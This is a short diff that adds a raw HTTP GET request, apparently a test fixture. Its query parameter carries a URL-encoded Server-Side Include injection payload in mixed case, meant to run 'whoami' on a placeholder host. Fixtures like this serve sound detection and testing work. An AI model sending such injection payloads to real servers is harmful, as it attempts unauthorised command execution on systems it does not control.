@@ -1,0 +1,4 @@
+GET /a?cmd=<!--%20%23eXeC%20cMd%3D"WhOaMi"%20--> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
